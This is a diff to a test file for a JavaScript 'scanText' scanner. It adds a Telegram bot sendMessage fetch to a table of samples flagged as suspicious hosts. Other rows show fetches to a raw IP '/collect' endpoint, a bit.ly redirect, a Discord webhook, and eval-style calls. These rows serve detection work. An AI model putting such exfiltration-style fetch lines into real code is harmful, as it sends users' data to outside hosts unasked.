@@ -17,6 +17,10 @@ describe("scanText", () => {
     ["suspicious-host", "fetch('http://185.23.10.4/collect')"],
     ["suspicious-host", "location = 'https://bit.ly/abc'"],
     ["suspicious-host", "fetch('https://discord.com/api/webhooks/1/x')"],
+    [
+      "suspicious-host",
+      "fetch(`https://api.telegram.org/bot${t}/sendMessage`)",
+    ],
     ["dynamic-eval", "eval(code)"],
     ["dynamic-eval", "const f = new Function('a', body)"],
     ["dynamic-eval", "setTimeout('alert(1)', 10)"],
